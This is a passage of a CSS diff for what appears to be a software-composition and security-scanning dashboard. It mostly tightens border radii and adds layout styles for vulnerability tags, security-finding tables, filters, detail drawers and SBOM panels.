+  background: #f7f8fa;
+  font-size: 12.5px;
+  line-height: 18px;
+  color: #374151;
+}
+.hero-tag em {
+  font-style: normal;
+  color: #6b7280;
+}
+/* 漏洞数标签：淡蓝底，数字块嵌在右侧（右侧圆角、左侧直角） */
+.hero-tag--vuln {
+  gap: 7px;
+  padding: 2px 2px 2px 10px;
+  background: #cadcf3;
+  color: #3a6cd0;
+}
+.hero-tag--vuln em { color: #2e60c6; }
+.hero-tag-count {
+  display: inline-flex;
+  align-items: center;
+  justify-content: center;
+  min-width: 22px;
+  /* 外层标签高 26px，数字块 24px：上下各留 1px 底色，像嵌在里面 */
+  height: 24px;
+  padding: 0 8px;
+  border-radius: 0 6px 6px 0;
+  background: #fff;
+  color: #2e60c6;
+  font-size: 11.5px;
+  font-weight: 600;
+  line-height: 1;
+}
 .hero-card {
   background: linear-gradient(145deg, #ffffff, #fafbfc);
   border: 1px solid #e5e7eb;
-  border-radius: 12px;
+  border-radius: 8px;
   box-shadow: 0 1px 3px rgba(0,0,0,0.04);
   overflow: hidden;
 }
@@ -2311,7 +2916,7 @@ const versionHistory = [
 /* ===== Buttons ===== */
 .btn {
   padding: 8px 16px;
-  border-radius: 8px;
+  border-radius: 6px;
   font-size: 14px;
   cursor: pointer;
   border: 1px solid #e5e7eb;
@@ -2323,6 +2928,9 @@ const versionHistory = [
 .btn-ghost:hover { background: #f9fafb; border-color: #d1d5db; }
 .btn-primary { background: #3861ce; border-color: #3861ce; color: #fff; font-weight: 600; }
 .btn-primary:hover { filter: brightness(0.92); }
+/* 下载 / 展开基线核查：品牌蓝 */
+.btn-brand { background: #255ac4; border-color: #255ac4; color: #fff; }
+.btn-brand:hover { background: #1f4dab; border-color: #1f4dab; filter: none; }
 .btn:disabled { opacity: 0.4; cursor: not-allowed; }
 
 @media (max-width: 720px) {
@@ -2365,7 +2973,7 @@ const versionHistory = [
   white-space: nowrap;
   transition: color .15s;
   font-family: inherit;
-  border-radius: 8px 8px 0 0;
+  border-radius: 6px 8px 0 0;
 }
 .tab:hover { color: #111827; background: #f9fafb; }
 .tab.is-active { color: #3861ce; font-weight: 600; }
@@ -2389,7 +2997,7 @@ const versionHistory = [
   margin-bottom: 12px;
   padding: 10px 14px;
   border: 1px solid #eef0f3;
-  border-radius: 10px;
+  border-radius: 6px;
   background: #fff;
   font-size: 12.5px;
   color: #6b7280;
@@ -2411,7 +3019,7 @@ const versionHistory = [
 .dep-state {
   margin-left: 6px;
   padding: 0 6px;
-  border-radius: 8px;
+  border-radius: 6px;
   background: #f3f4f6;
   color: #9ca3af;
   font-size: 10.5px;
@@ -2484,7 +3092,7 @@ const versionHistory = [
 .sd-readme-body .rd-badges { display: flex; flex-wrap: wrap; gap: 6px; margin: 0 0 12px; }
 .sd-readme-body .rd-badge {
   padding: 2px 8px;
-  border-radius: 10px;
+  border-radius: 6px;
   background: #f3f4f6;
   color: #6b7280;
   font-size: 11px;
@@ -2502,7 +3110,7 @@ const versionHistory = [
 .sd-readme-body .rd-pre {
   margin: 0 0 10px;
   padding: 10px 12px;
-  border-radius: 8px;
+  border-radius: 6px;
   background: #0f172a;
   color: #e2e8f0;
   font-size: 12px;
@@ -2541,7 +3149,7 @@ const versionHistory = [
 .sd-factbar {
   background: #fff;
   border: 1px solid #edf0f3;
-  border-radius: 10px;
+  border-radius: 6px;
   padding: 16px 26px;
 }
 .sd-factbar-list {
@@ -2653,7 +3261,7 @@ const versionHistory = [
 .sd-panel {
   background: #fff;
   border: 1px solid #edf0f3;
-  border-radius: 10px;
+  border-radius: 6px;
   padding: 16px 18px 12px;
 }
 
@@ -2744,7 +3352,7 @@ const versionHistory = [
 .sd-code-box {
   position: relative;
   border: 1px solid #e8eaed;
-  border-radius: 8px;
+  border-radius: 6px;
   background: #fafbfc;
   overflow: hidden;
 }
@@ -2853,7 +3461,7 @@ const versionHistory = [
 .info-card-fill {
   background: #fff;
   border: 1px solid #edf0f3;
-  border-radius: 12px;
+  border-radius: 8px;
   padding: 16px 16px;
   display: flex;
   flex-direction: column;
@@ -3107,7 +3715,7 @@ const versionHistory = [
   margin-bottom: 8px;
   background: #fafafa;
   border: 1px solid #eceef2;
-  border-radius: 10px;
+  border-radius: 6px;
 }
 .sk-version-left { display: flex; align-items: center; gap: 8px; }
 .sk-version-mid { display: flex; flex: 1; gap: 16px; }
@@ -3128,7 +3736,7 @@ const versionHistory = [
 
 .stat-card {
   background: #f9fafb;
-  border-radius: 10px;
+  border-radius: 6px;
   padding: 14px 10px;
   text-align: center;
   border: 1px solid transparent;
@@ -3158,7 +3766,7 @@ const versionHistory = [
   justify-content: center;
   width: 44px;
   height: 44px;
-  border-radius: 12px;
+  border-radius: 8px;
   color: #fff;
   flex-shrink: 0;
 }
@@ -3242,7 +3850,7 @@ const versionHistory = [
 .fancy-stat {
   background: #fff;
   border: 1px solid #e5e7eb;
-  border-radius: 10px;
+  border-radius: 6px;
   padding: 9px 8px;
   text-align: center;
   transition: transform 0.15s, background 0.15s, border-color 0.15s;
@@ -3319,7 +3927,7 @@ const versionHistory = [
   z-index: 1;
   background: #f8f9fa;
   border-bottom: 1px solid #e5e7eb;
-  border-radius: 8px 8px 0 0;
+  border-radius: 6px 8px 0 0;
   font-size: 11px;
   font-weight: 700;
   color: #6b7280;
@@ -3451,7 +4059,7 @@ const versionHistory = [
   background: linear-gradient(135deg, rgba(56, 97, 206, 0.08), rgba(56, 97, 206, 0.02));
   border: 1px solid rgba(56, 97, 206, 0.18);
   border-left: 4px solid #3861ce;
-  border-radius: 12px;
+  border-radius: 8px;
 }
 .vuln-tip.is-clean {
   background: linear-gradient(135deg, rgba(22, 163, 74, 0.08), rgba(22, 163, 74, 0.02));
@@ -3604,7 +4212,7 @@ const versionHistory = [
   padding: 14px 16px 13px;
   border: 1px solid #edf0f3;
   border-left: 3px solid rgba(56, 97, 206, 0.55);
-  border-radius: 10px;
+  border-radius: 6px;
   background: #fff;
   cursor: pointer;
   text-align: left;
@@ -3692,7 +4300,7 @@ const versionHistory = [
   margin-bottom: 16px;
   padding: 9px 12px;
   border: 1px solid rgba(56, 97, 206, 0.22);
-  border-radius: 8px;
+  border-radius: 6px;
   background: #fff7f8;
   font-size: 12.5px;
   color: #9f1239;
@@ -3882,7 +4490,7 @@ const versionHistory = [
   justify-content: center;
   width: 32px;
   height: 32px;
-  border-radius: 9px;
+  border-radius: 6px;
   font-size: 14px;
   font-weight: 800;
   color: #fff;
@@ -3912,7 +4520,7 @@ const versionHistory = [
   padding: 12px 14px;
   background: #f9fafb;
   border: 1px solid #eceef2;
-  border-radius: 10px;
+  border-radius: 6px;
   font-size: 13px;
 }
 .lic-attr-count-name {
@@ -4002,7 +4610,7 @@ const versionHistory = [
   justify-content: center;
   gap: 3px;
   padding: 8px 4px;
-  border-radius: 8px;
+  border-radius: 6px;
   font-size: 11px;
   font-weight: 600;
   text-align: center;
@@ -4138,7 +4746,7 @@ const versionHistory = [
   word-break: break-word;
   background: #f9fafb;
   border: 1px solid #eceef2;
-  border-radius: 10px;
+  border-radius: 6px;
   padding: 12px 14px;
 }
 
@@ -4199,7 +4807,7 @@ const versionHistory = [
   padding: 8px 12px;
   background: #f9fafb;
   border: 1px solid #eceef2;
-  border-radius: 8px;
+  border-radius: 6px;
   font-size: 13px;
 }
 .mal-engine-name { color: #374151; font-weight: 500; }
@@ -4257,6 +4865,264 @@ const versionHistory = [
   font-weight: 500;
 }
 
+/* 安全检测：恶意代码与敏感信息共用一组子页签、筛选表格和详情抽屉 */
+.security-subtabs {
+  display: flex;
+  flex-wrap: wrap;
+  gap: 8px;
+  margin: 0 0 16px;
+  padding: 0;
+  border: 0;
+  background: none;
+}
+.security-subtabs button {
+  padding: 6px 16px;
+  border: 1px solid #dfe3ea;
+  border-radius: 50px;
+  background: #fff;
+  color: #6b7280;
+  font: inherit;
+  font-size: 13px;
+  cursor: pointer;
+  transition: border-color 0.15s, color 0.15s;
+}
+.security-subtabs button:hover { border-color: #a9c6ec; color: #005BCB; }
+.security-subtabs button.is-active {
+  border-color: #005BCB;
+  color: #005BCB;
+}
+.security-subpanel { min-width: 0; }
+.security-list-card { min-width: 0; padding-bottom: 10px; }
+/* 恶意代码扫描：标题与文件搜索框同一行 */
+.security-card-header {
+  display: flex;
+  align-items: center;
+  justify-content: space-between;
+  gap: 12px;
+}
+.security-file-search {
+  width: 260px;
+  height: 28px;
+  /* 左侧留出图标位置 */
+  padding: 0 11px 0 30px;
+  border: 1px solid #e3e8ef;
+  border-radius: 6px;
+  background-color: #f6f8fa;
+  background-image: url("data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' width='14' height='14' viewBox='0 0 24 24' fill='none' stroke='%2398a2b3' stroke-width='2' stroke-linecap='round'%3E%3Ccircle cx='11' cy='11' r='7'/%3E%3Cpath d='M20 20l-3.6-3.6'/%3E%3C/svg%3E");
+  background-repeat: no-repeat;
+  background-position: 10px center;
+  background-size: 13px 13px;
+  font-size: 12.5px;
+  color: #1f2937;
+}
+.security-file-search::placeholder { color: #98a2b3; }
+.security-file-search:focus { outline: none; border-color: #c7d2e0; background-color: #f0f3f7; }
+.security-filter-row {
+  display: grid;
+  grid-template-columns: repeat(5, minmax(120px, 1fr)) minmax(220px, 1.3fr) auto;
+  gap: 10px;
+  margin: 12px 0 16px;
+}
+/* 三个子页签筛选行统一：控件高度比默认矮 6px */
+.security-filter-row--malware,
+.security-filter-row--sensitive {
+  grid-template-columns: repeat(4, minmax(120px, 1fr)) auto;
+}
+.security-filter-row--bad {
+  grid-template-columns: repeat(3, minmax(120px, 1fr)) auto;
+}
+.security-filter-row--malware select,
+.security-filter-row--malware .security-reset,
+.security-filter-row--sensitive select,
+.security-filter-row--sensitive .security-reset,
+.security-filter-row--bad select,
+.security-filter-row--bad .security-reset {
+  height: 32px;
+}
+.security-filter-row select,
+.security-filter-row input,
+.security-reset,
+.security-pager select {
+  min-width: 0;
+  height: 32px;
+  padding: 0 11px;
+  border: 1px solid #d8dde6;
+  border-radius: 5px;
+  background: #fff;
+  color: #374151;
+  font: inherit;
+  font-size: 12px;
+}
+.security-filter-row input { grid-column: 6; }
+.security-reset { cursor: pointer; white-space: nowrap; }
+.security-reset:hover { background: #f9fafb; }
+.security-table-wrap { width: 100%; overflow-x: auto; }
+.security-table { width: 100%; min-width: 820px; border-collapse: collapse; table-layout: fixed; }
+.security-table:not(.security-table--bad) th:nth-child(1) { width: 15%; }
+.security-table:not(.security-table--bad) th:nth-child(2) { width: 12%; }
+.security-table:not(.security-table--bad) th:nth-child(3) { width: 13%; }
+.security-table:not(.security-table--bad) th:nth-child(4) { width: 16%; }
+.security-table:not(.security-table--bad) th:nth-child(5) { width: 9%; }
+.security-table:not(.security-table--bad) th:nth-child(6) { width: 8%; }
+.security-table:not(.security-table--bad) th:nth-child(7) { width: 27%; }
+.security-table--bad { min-width: 880px; }
+.security-table--bad th:nth-child(1) { width: 22%; }
+.security-table--bad th:nth-child(2) { width: 14%; }
+.security-table--bad th:nth-child(3) { width: 20%; }
+.security-table--bad th:nth-child(4) { width: 12%; }
+.security-table--bad th:nth-child(5) { width: 32%; }
+.security-table th {
+  padding: 12px 10px;
+  background: #f3f4f6;
+  color: #858b95;
+  font-size: 12px;
+  font-weight: 600;
+  text-align: left;
+  white-space: nowrap;
+}
+.security-table th:first-child { border-radius: 6px 0 0 0; }
+.security-table th:last-child { border-radius: 0 8px 0 0; }
+.security-table td {
+  padding: 12px 10px;
+  border-bottom: 1px solid #e9edf3;
+  color: #30343b;
+  font-size: 12px;
+  line-height: 1.5;
+  overflow-wrap: anywhere;
+}
+/* 最后一行不画下边框，避免表格底部多出一条线叠着空白 */
+.security-table tbody tr:last-child td { border-bottom: 0; }
+.security-table tbody tr:not(:has(.security-empty)) { cursor: pointer; }
+.security-table tbody tr:hover { background: #f8faff; }
+.security-file-link { padding: 0; border: 0; background: none; color: #1670d2; font: inherit; text-align: left; cursor: pointer; }
+.security-severity, .security-confidence { display: inline-block; font-weight: 600; white-space: nowrap; }
+.security-severity.is-critical, .security-confidence.is-critical { color: #be123c; }
+.security-severity.is-high, .security-confidence.is-high { color: #e11d48; }
+.security-severity.is-medium, .security-confidence.is-medium { color: #f97316; }
+.security-severity.is-low, .security-confidence.is-low { color: #8b929d; }
+.security-empty { padding: 32px !important; text-align: center; color: #9ca3af !important; }
+.security-pager { display: flex; align-items: center; justify-content: space-between; gap: 12px; padding: 8px 2px 0; color: #8b929d; font-size: 12px; }
+.security-pager > div { display: flex; align-items: center; gap: 10px; color: #374151; }
+.security-pager button { width: 30px; height: 30px; border: 1px solid #e5e7eb; border-radius: 6px; background: #fff; cursor: pointer; }
+.security-pager button:disabled { color: #c4c8d0; cursor: not-allowed; }
+.security-detail-overlay { position: fixed; inset: 0; z-index: 1200; display: flex; justify-content: flex-end; background: rgba(17,24,39,.45); }
+.security-detail-drawer { display: flex; flex-direction: column; width: min(620px, 54vw); height: 100%; background: #fff; box-shadow: -8px 0 28px rgba(15,23,42,.12); }
+.security-detail-header { display: flex; align-items: center; justify-content: space-between; min-height: 54px; padding: 0 22px; border-bottom: 1px solid #e5e7eb; }
+.security-detail-header h3 { margin: 0; color: #111827; font-size: 16px; }
+.security-detail-header button { width: 30px; height: 30px; border: 0; border-radius: 6px; background: transparent; color: #6b7280; font-size: 22px; cursor: pointer; }
+.security-detail-header button:hover { background: #f3f4f6; }
+.security-detail-body { flex: 1; overflow-y: auto; padding: 18px 22px 28px; }
+.security-detail-section { margin-bottom: 22px; }
+.security-detail-section h4 { margin: 0 0 12px; color: #111827; font-size: 13px; font-weight: 700; }
+.security-detail-meta { margin: 0; }
+.security-detail-meta > div { display: grid; grid-template-columns: 82px minmax(0, 1fr); gap: 12px; padding: 7px 0; border-bottom: 1px solid #f1f2f4; font-size: 12px; }
+.security-detail-meta dt { color: #9ca3af; }
+.security-detail-meta dd { min-width: 0; margin: 0; color: #374151; overflow-wrap: anywhere; }
+/* 恶意代码详情：只留两行基础信息，行间不加分割线 */
+.security-detail-meta--plain > div { padding: 4px 0; border-bottom: 0; }
+.security-detail-meta--plain dd { display: flex; align-items: flex-start; gap: 6px; }
+.security-detail-text { min-width: 0; overflow-wrap: anywhere; }
+/* 复制按钮：纯图标，无边框底色 */
+.security-copy-btn {
+  display: inline-flex;
+  align-items: center;
+  justify-content: center;
+  flex-shrink: 0;
+  width: 22px;
+  height: 22px;
+  padding: 0;
+  border: 0;
+  background: none;
+  color: #9ca3af;
+  cursor: pointer;
+}
+.security-copy-btn:hover { color: #255ac4; }
+/* 威胁内容表格：灰色表头 */
+.security-detail-table {
+  width: 100%;
+  overflow: hidden;
+  border: 1px solid #e5e7eb;
+  border-radius: 5px;
+  border-collapse: separate;
+  border-spacing: 0;
+  font-size: 12px;
+}
+.security-detail-table th { padding: 8px 12px; background: #f4f4f4; color: #374151; font-weight: 600; text-align: left; }
+.security-detail-table td { padding: 10px 12px; color: #374151; line-height: 1.6; }
+/* 敏感信息：检测结果行区域自身滚动（滚动条只出现在行区域） */
+.sd-trace-scroll { max-height: 240px; overflow-y: auto; border: 1px solid #e5e7eb; border-top: 0; border-radius: 0 0 4px 4px; }
+/* 敏感信息：检测结果表格（行可点选） */
+.sd-trace-table { width: 100%; border-collapse: collapse; table-layout: fixed; font-size: 12px; }
+/* 表头与行区域拼成一个 4px 圆角外框 */
+.sd-trace-table--head { border: 1px solid #e5e7eb; border-bottom: 0; border-radius: 4px 4px 0 0; }
+.sd-col-file { width: 40%; }
+.sd-col-line { width: 12%; }
+.sd-col-desc { width: 48%; }
+.sd-trace-table th { padding: 8px 10px; background: #f4f4f4; color: #374151; font-weight: 600; text-align: left; }
+.sd-trace-table tbody td { padding: 7px 10px; border-top: 1px solid #eef1f5; color: #374151; }
+.sd-trace-table tbody tr { cursor: pointer; }
+.sd-trace-table tbody tr:hover { background: #f8fafc; }
+.sd-trace-table tbody tr.is-active { background: #eef4ff; }
+.sd-trace-table tbody tr.is-active td { color: #255ac4; }
+/* 敏感信息：当前文件名（当次只展示一个文件，主题蓝） */
+.sd-file-name {
+  padding: 6px 12px;
+  overflow: hidden;
+  border: 1px solid #cfe0f7;
+  border-bottom: 0;
+  border-radius: 5px 5px 0 0;
+  background: #f2f7fd;
+  color: #005BCB;
+  font-size: 12px;
+  font-weight: 600;
+  text-overflow: ellipsis;
+  white-space: nowrap;
+}
+/* Java 高亮配色：v-html 生成的 span 无 scoped 标记，需 deep 穿透 */
+.sd-code-line :deep(.sd-tk-kw) { color: #005BCB; font-weight: 600; }
+.sd-code-line :deep(.sd-tk-str) { color: #0f7a4f; }
+.sd-code-line :deep(.sd-tk-com) { color: #9aa4b2; font-style: italic; }
+.sd-code-line :deep(.sd-tk-num) { color: #b45309; }
+.sd-code-line :deep(.sd-tk-anno) { color: #7c3aed; }
+/* 敏感信息：代码文件渲染框（固定高度、命中行高亮） */
+.sd-code-box { height: 260px; overflow: auto; padding: 8px 0; border: 1px solid #e5e7eb; border-radius: 0 0 5px 5px; background: #fff; }
+.sd-code-line { display: grid; grid-template-columns: 46px minmax(0, 1fr); padding: 0 10px; font: 11.5px/1.7 ui-monospace, SFMono-Regular, Menlo, monospace; color: #374151; }
+.sd-code-line.is-hit { background: #fdf3d3; }
+.sd-code-num { color: #9ca3af; text-align: right; padding-right: 10px; user-select: none; }
+.sd-code-line code { white-space: pre-wrap; overflow-wrap: anywhere; }
+.security-detail-result, .security-detail-content { padding: 13px 14px; border: 1px solid #e5e7eb; border-radius: 5px; color: #374151; font-size: 12px; line-height: 1.6; }
+.security-detail-result { background: #f8fafc; font-weight: 600; }
+/* 不良信息处置建议：三类结论统一展示 */
+.security-detail-advice {
+  padding: 12px 14px;
+  border: 1px solid #e5e7eb;
+  border-radius: 5px;
+  background: #f8fafc;
+  color: #374151;
+  font-size: 12px;
+  line-height: 1.6;
+}
+.security-detail-log { margin-bottom: 10px; padding: 12px 14px; border-radius: 6px; background: #f4f6f8; color: #4b5563; }
+.security-detail-log strong { font-size: 12px; }
+.security-detail-log pre { margin: 10px 0 0; white-space: pre-wrap; overflow-wrap: anywhere; font: 11px/1.65 ui-monospace, SFMono-Regular, Menlo, monospace; }
+.security-detail-empty { margin: 0; color: #9ca3af; font-size: 12px; }
+.bad-info-code { overflow-x: auto; padding: 10px 0; border: 1px solid #e5e7eb; border-radius: 5px; background: #f8fafc; color: #374151; font: 12px/1.7 ui-monospace, SFMono-Regular, Menlo, monospace; }
+.bad-info-code-line { display: grid; grid-template-columns: 46px minmax(0,1fr); min-width: max-content; padding: 0 12px; }
+.bad-info-line-number { padding-right: 12px; color: #9ca3af; text-align: right; user-select: none; }
+.bad-info-code-line code { white-space: pre; }
+.bad-info-code-line mark { border-radius: 2px; background: #fee2e2; color: #b91c1c; }
+@media (max-width: 980px) {
+  .security-filter-row { grid-template-columns: repeat(2, minmax(140px, 1fr)); }
+  .security-filter-row input { grid-column: auto; }
+  .security-filter-row .security-reset { justify-self: start; }
+  .security-detail-drawer { width: min(620px, 88vw); }
+}
+@media (max-width: 560px) {
+  .security-filter-row { grid-template-columns: 1fr; }
+  .security-pager { align-items: flex-start; flex-direction: column; }
+  .security-pager > div { flex-wrap: wrap; }
+}
+
 /* ============================================================
    SBOM — 软件物料清单
    ============================================================ */
@@ -4280,7 +5146,7 @@ const versionHistory = [
   padding: 14px 10px;
   background: linear-gradient(145deg, #f8f9fb, #f3f4f6);
   border: 1px solid #eceef2;
-  border-radius: 12px;
+  border-radius: 8px;
 }
 .sbom-hero-num {
   font-size: 34px;
@@ -4369,7 +5235,7 @@ const versionHistory = [
   padding: 12px;
   background: #f9fafb;
   border: 1px solid #eceef2;
-  border-radius: 12px;
+  border-radius: 8px;
   min-height: 58px;
 }
 .sbom-risk-ico {
@@ -4378,7 +5244,7 @@ const versionHistory = [
   justify-content: center;
   width: 34px;
   height: 34px;
-  border-radius: 10px;
+  border-radius: 6px;
   font-size: 15px;
   color: #fff;
   flex-shrink: 0;
@@ -4583,7 +5449,7 @@ const versionHistory = [
   margin-bottom: 6px;
   background: #fafafa;
   border: 1px solid #eceef2;
-  border-radius: 10px;
+  border-radius: 6px;
   cursor: pointer;
   transition: all .15s;
 }
